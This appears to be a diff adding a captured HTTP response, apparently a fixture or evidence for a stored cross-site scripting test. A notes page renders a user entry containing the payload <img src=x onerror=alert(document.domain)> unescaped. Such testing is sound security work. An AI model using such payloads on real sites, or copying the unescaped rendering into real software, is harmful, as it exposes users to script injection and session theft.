@@ -1,0 +1,7 @@
+HTTP/1.1 200 OK
+date: Sun, 06 Dec 2026 09:51:31 GMT
+server: uvicorn
+content-length: 114
+content-type: text/html; charset=utf-8
+
+<html><body><h1>Notes</h1><ul><li><b>alice</b>: <img src=x onerror=alert(document.domain)></li></ul></body></html>
